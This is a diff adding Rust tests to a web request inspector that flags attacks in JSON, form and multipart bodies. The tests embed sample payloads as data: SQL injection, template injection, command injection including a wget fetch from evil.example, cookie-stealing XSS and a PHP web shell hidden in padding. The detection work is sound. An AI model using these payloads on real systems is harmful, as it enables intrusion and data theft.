@@ -573,3 +573,357 @@ fn oversize_flag_can_be_turned_off() {
     w.max_body_len = 1 << 20;
     assert!(request_score(&w, &[], Some("application/json"), big.as_bytes()) >= BLOCK);
 }
+
+/// A multipart body from raw part header blocks (each without its trailing empty line).
+fn multipart_raw(parts: &[(&str, &[u8])]) -> (String, Vec<u8>) {
+    let b = "----pgboundary7MA4YWxk";
+    let mut body = Vec::new();
+    for (head, content) in parts {
+        body.extend_from_slice(format!("--{b}\r\n{head}\r\n\r\n").as_bytes());
+        body.extend_from_slice(content);
+        body.extend_from_slice(b"\r\n");
+    }
+    body.extend_from_slice(format!("--{b}--\r\n").as_bytes());
+    (format!("multipart/form-data; boundary={b}"), body)
+}
+
+/// Long values are inspected in windows that share at least 1 KiB. The next window used to
+/// start after the first whitespace in the last 1 KiB, so a payload whose own space sat on
+/// the last byte of a window was in neither window whole (`admin' --` scored 0).
+#[test]
+fn window_boundaries_cannot_split_a_payload() {
+    let w = Inspector::new();
+    let json = Some("application/json");
+    for payload in [
+        "admin' --",
+        "') OR ('a'='a",
+        "\" OR \"\"=\"",
+        "{{ config.items() }}",
+        "{{ 7*7 }}",
+        "| id",
+        "&& whoami",
+        "1; DROP TABLE users--",
+        "; wget http://evil.example/x -O /tmp/x",
+        "<svg onload=alert(document.domain)>",
+    ] {
+        let k = payload.find(' ').unwrap();
+        // the payload's first space at each byte near the end of the first window
+        for at in [8191, 8190, 8192 - 1024, 8192 - 1024 - 256, 8000] {
+            let v = format!("{}{payload}", "a".repeat(at - k));
+            let body = format!("{{\"q\":{v:?}}}");
+            assert!(
+                request_score(&w, &[], json, body.as_bytes()) >= BLOCK,
+                "{payload} at {at}"
+            );
+        }
+    }
+    // a form value split at a raw TAB (PHP and most form parsers accept one)
+    let p = "admin%27\t--";
+    let f = format!("q={}{p}", "a".repeat(8191 - p.find('\t').unwrap()));
+    let ct = Some("application/x-www-form-urlencoded");
+    assert!(request_score(&w, &[], ct, f.as_bytes()) >= BLOCK, "form");
+    // prose around the boundary stays clean
+    for at in [8000, 8150, 8191] {
+        let v = format!("{}{}", "word ".repeat(at / 5), prose(4000));
+        let body = format!("{{\"bio\":{v:?}}}");
+        assert!(
+            request_score(&w, &[], json, body.as_bytes()) < BLOCK,
+            "prose at {at}"
+        );
+    }
+}
+
+/// The client picks the Content-Type, and Go, PHP and Flask apps parse a JSON body whatever
+/// it says: a body that reads as JSON or a form is flagged past the inspected size under
+/// any type. A file-type header used to switch the flag off (`image/png` with a padded
+/// JSON body scored 0). Real files of any type, or none, are not flagged.
+#[test]
+fn the_content_not_the_header_decides_what_is_a_file() {
+    let w = Inspector::new();
+    let big = format!("{{\"pad\":\"{}\",\"q\":\"{SQLI}\"}}", "b".repeat(70_000));
+    let form = format!("pad={}&q={}", "b".repeat(70_000), SQLI.replace(' ', "+"));
+    for ct in [
+        "application/octet-stream",
+        "image/png",
+        "text/csv",
+        "application/vnd.ms-excel",
+        "application/pdf",
+        "text/plain",
+    ] {
+        assert!(
+            request_score(&w, &[], Some(ct), big.as_bytes()) >= BLOCK,
+            "JSON as {ct}"
+        );
+        assert!(
+            request_score(&w, &[], Some(ct), form.as_bytes()) >= BLOCK,
+            "form as {ct}"
+        );
+    }
+    // A form body is a form whatever it holds: frameworks parse `&q=` out of binary or
+    // CSV-looking padding too.
+    let ct = Some("application/x-www-form-urlencoded");
+    let mut bin = noise(70_000, 4);
+    bin.retain(|&c| c != b'&');
+    bin.extend_from_slice(b"&q=%27+UNION+SELECT+username,password+FROM+users--");
+    assert!(request_score(&w, &[], ct, &bin) >= BLOCK, "binary form");
+    // a small form-shaped body under another type is inspected as a form
+    let small = format!("a=1&q={}", SQLI.replace(' ', "+"));
+    assert!(request_score(&w, &[], Some("application/octet-stream"), small.as_bytes()) >= BLOCK);
+    // files: binary content, plain text and CSV, whatever the type (`curl -T` sends none)
+    let image = noise(300_000, 8);
+    let text = prose(300_000);
+    let csv = (0..20_000)
+        .map(|i| format!("{i},O'Brien,42.50\n"))
+        .collect::<Vec<_>>()
+        .concat();
+    for ct in [
+        None,
+        Some("application/octet-stream"),
+        Some("image/jpeg"),
+        Some("text/plain"),
+    ] {
+        assert!(
+            request_score(&w, &[], ct, &image) < BLOCK,
+            "image as {ct:?}"
+        );
+        assert!(
+            request_score(&w, &[], ct, text.as_bytes()) < BLOCK,
+            "text as {ct:?}"
+        );
+        assert!(
+            request_score(&w, &[], ct, csv.as_bytes()) < BLOCK,
+            "csv as {ct:?}"
+        );
+    }
+    // server code far into a file is still found
+    let mut shell = noise(300_000, 9);
+    shell.extend_from_slice(b"<?php system($_GET['c']); ?>");
+    assert!(
+        request_score(&w, &[], None, &shell) >= BLOCK,
+        "polyglot, no type"
+    );
+}
+
+/// Limits apply to the bytes received. Invalid UTF-8 is read as U+FFFD (3 bytes) and UTF-16
+/// CJK text grows by half, so a Latin-1 body under the body limit used to be flagged as a
+/// value over the value limit.
+#[test]
+fn limits_apply_to_raw_bytes() {
+    let w = Inspector::new();
+    let latin1 = |n: usize| -> Vec<u8> {
+        prose(n)
+            .bytes()
+            .take(n)
+            .enumerate()
+            .map(|(i, c)| {
+                if i % 8 == 0 && c.is_ascii_lowercase() {
+                    0xE9
+                } else {
+                    c
+                }
+            })
+            .collect()
+    };
+    let text = latin1(60_000);
+    let ct = Some("text/plain; charset=iso-8859-1");
+    assert!(request_score(&w, &[], ct, &text) < BLOCK, "Latin-1 text");
+    let mut xml = b"<note><p>".to_vec();
+    xml.extend_from_slice(&latin1(58_000));
+    xml.extend_from_slice(b"</p></note>");
+    let ct = Some("application/xml; charset=windows-1252");
+    assert!(request_score(&w, &[], ct, &xml) < BLOCK, "windows-1252 XML");
+    let mut form = b"comment=".to_vec();
+    form.extend(
+        latin1(60_000)
+            .iter()
+            .map(|&c| if c == b' ' { b'+' } else { c }),
+    );
+    let ct = Some("application/x-www-form-urlencoded; charset=iso-8859-1");
+    assert!(request_score(&w, &[], ct, &form) < BLOCK, "Latin-1 form");
+    let field = latin1(60_000);
+    let (ct, body) = multipart_raw(&[("Content-Disposition: form-data; name=\"bio\"", &field)]);
+    assert!(
+        request_score(&w, &[], Some(&ct), &body) < BLOCK,
+        "Latin-1 field"
+    );
+    let cjk = format!("<n>{}</n>", "日本語のテキストです。".repeat(1900));
+    let utf16: Vec<u8> = [0xFF, 0xFE]
+        .into_iter()
+        .chain(cjk.encode_utf16().flat_map(u16::to_le_bytes))
+        .collect();
+    assert!(
+        request_score(&w, &[], Some("application/xml"), &utf16) < BLOCK,
+        "UTF-16"
+    );
+    // the text is inspected whole: a payload at its end is found
+    let mut attack = latin1(60_000);
+    attack.extend_from_slice(SQLI.as_bytes());
+    let ct = Some("text/plain; charset=iso-8859-1");
+    assert!(
+        request_score(&w, &[], ct, &attack) >= BLOCK,
+        "payload after Latin-1"
+    );
+}
+
+/// A part with `filename=""` is an ordinary value to Go and ASP.NET Core. It used to be a
+/// file: past the text-file budget it was not inspected at all, and a leading NUL made it
+/// binary (only server code was looked for).
+#[test]
+fn empty_file_names_are_inspected_as_fields() {
+    let w = Inspector::new();
+    let doc = prose(66_000);
+    let text_file = "Content-Disposition: form-data; name=\"doc\"; filename=\"a.txt\"\r\nContent-Type: text/plain";
+    let empty = "Content-Disposition: form-data; name=\"q\"; filename=\"\"";
+    let (ct, body) = multipart_raw(&[(text_file, doc.as_bytes()), (empty, SQLI.as_bytes())]);
+    assert!(
+        request_score(&w, &[], Some(&ct), &body) >= BLOCK,
+        "after a text file"
+    );
+    let padded = format!("{}{SQLI}", "a".repeat(70_000));
+    let (ct, body) = multipart_raw(&[(empty, padded.as_bytes())]);
+    assert!(request_score(&w, &[], Some(&ct), &body) >= BLOCK, "padded");
+    let (ct, body) = multipart_raw(&[(empty, b"\0<script>alert(document.cookie)</script>")]);
+    assert!(
+        request_score(&w, &[], Some(&ct), &body) >= BLOCK,
+        "leading NUL"
+    );
+    let star = "Content-Disposition: form-data; name=\"q\"; filename*=UTF-8''; filename=\"a.txt\"";
+    let (ct, body) = multipart_raw(&[(text_file, doc.as_bytes()), (star, SQLI.as_bytes())]);
+    assert!(
+        request_score(&w, &[], Some(&ct), &body) >= BLOCK,
+        "empty filename*"
+    );
+    // a text file with a stray NUL is still text, so a payload in it is found
+    let file = "Content-Disposition: form-data; name=\"f\"; filename=\"x.html\"\r\nContent-Type: text/html";
+    let (ct, body) = multipart_raw(&[(file, b"\0<script>alert(document.cookie)</script>")]);
+    assert!(
+        request_score(&w, &[], Some(&ct), &body) >= BLOCK,
+        "NUL in a text file"
+    );
+    // benign: an empty file input (what a browser sends), and a text file with a NUL
+    let (ct, body) = multipart_raw(&[
+        (
+            "Content-Disposition: form-data; name=\"title\"",
+            b"O'Brien's notes",
+        ),
+        (
+            "Content-Disposition: form-data; name=\"attachment\"; filename=\"\"\r\nContent-Type: application/octet-stream",
+            b"",
+        ),
+    ]);
+    assert!(
+        request_score(&w, &[], Some(&ct), &body) < BLOCK,
+        "empty file input"
+    );
+    let mut notes = prose(3000).into_bytes();
+    notes.insert(100, 0);
+    let file = "Content-Disposition: form-data; name=\"f\"; filename=\"notes.txt\"\r\nContent-Type: text/plain";
+    let (ct, body) = multipart_raw(&[(file, &notes)]);
+    assert!(
+        request_score(&w, &[], Some(&ct), &body) < BLOCK,
+        "text file with a NUL"
+    );
+}
+
+/// Uploads of many files: files don't count against the 256-field cap (300 photos used
+/// to be flagged); past 1 024 parts, or 256 fields, the body is flagged.
+#[test]
+fn many_files_in_one_upload() {
+    let w = Inspector::new();
+    let photos = |n: usize| {
+        let heads: Vec<String> = (0..n)
+            .map(|i| format!("Content-Disposition: form-data; name=\"photos[]\"; filename=\"IMG_{i:04}.jpg\"\r\nContent-Type: image/jpeg"))
+            .collect();
+        let images: Vec<Vec<u8>> = (0..n).map(|i| noise(1500, i as u64)).collect();
+        let parts: Vec<(&str, &[u8])> = heads
+            .iter()
+            .zip(&images)
+            .map(|(h, c)| (h.as_str(), c.as_slice()))
+            .collect();
+        multipart_raw(&parts)
+    };
+    for n in [300, 1000] {
+        let (ct, body) = photos(n);
+        assert!(
+            request_score(&w, &[], Some(&ct), &body) < BLOCK,
+            "{n} photos"
+        );
+    }
+    let (ct, body) = photos(1100);
+    assert!(
+        request_score(&w, &[], Some(&ct), &body) >= BLOCK,
+        "1 100 parts"
+    );
+    // a payload after 300 photos is inspected
+    let heads: Vec<String> = (0..300)
+        .map(|i| format!("Content-Disposition: form-data; name=\"p\"; filename=\"{i}.jpg\""))
+        .collect();
+    let image = noise(500, 1);
+    let mut parts: Vec<(&str, &[u8])> = heads
+        .iter()
+        .map(|h| (h.as_str(), image.as_slice()))
+        .collect();
+    parts.push((
+        "Content-Disposition: form-data; name=\"q\"",
+        SQLI.as_bytes(),
+    ));
+    let (ct, body) = multipart_raw(&parts);
+    assert!(
+        request_score(&w, &[], Some(&ct), &body) >= BLOCK,
+        "after 300 photos"
+    );
+}
+
+/// Part names and file names come from the part's header block, which is read up to
+/// 8 KiB, and they count against the field budget: a body of huge names used to cost
+/// seconds of CPU (86 parts with 60 KB names: 5.4 s) and a 10 MiB name ~122 MiB.
+#[test]
+fn part_names_are_bounded() {
+    let w = Inspector::new();
+    // a header block of megabytes is cut and flagged; the next part is still inspected
+    let mut body = b"--b\r\nContent-Disposition: form-data; name=\"".to_vec();
+    body.extend(std::iter::repeat_n(0xFFu8, 2 << 20));
+    body.extend_from_slice(
+        b"\"\r\n\r\nx\r\n--b\r\nContent-Disposition: form-data; name=\"q\"\r\n\r\n",
+    );
+    body.extend_from_slice(SQLI.as_bytes());
+    body.extend_from_slice(b"\r\n--b--\r\n");
+    let headers: Vec<(String, String)> = Vec::new();
+    let r = w.inspect(&HttpRequest {
+        path_and_query: "/upload",
+        headers: &headers,
+        content_type: Some("multipart/form-data; boundary=b"),
+        body: &body,
+    });
+    assert!(
+        r.findings
+            .iter()
+            .any(|f| f.indicators == ["inspection_limit"]),
+        "{:?}",
+        r.findings
+    );
+    assert!(
+        r.findings
+            .iter()
+            .any(|f| f.location == "body:q" && f.score >= BLOCK)
+    );
+    // long names fill the field budget: flagged, and the rest isn't parsed
+    let name = "n".repeat(8000);
+    let heads: Vec<String> = (0..20)
+        .map(|i| {
+            format!("Content-Disposition: form-data; name=\"{name}{i}\"; filename=\"{name}.txt\"")
+        })
+        .collect();
+    let parts: Vec<(&str, &[u8])> = heads.iter().map(|h| (h.as_str(), &b"x"[..])).collect();
+    let (ct, body) = multipart_raw(&parts);
+    assert!(
+        request_score(&w, &[], Some(&ct), &body) >= BLOCK,
+        "names past the budget"
+    );
+    // ordinary names are fine
+    let (ct, body) = multipart_raw(&[(
+        "Content-Disposition: form-data; name=\"résumé\"; filename=\"John O'Brien - CV (final).pdf\"",
+        &b"%PDF-1.7\n\x00\x01\x02"[..],
+    )]);
+    assert!(request_score(&w, &[], Some(&ct), &body) < BLOCK, "a CV");
+}
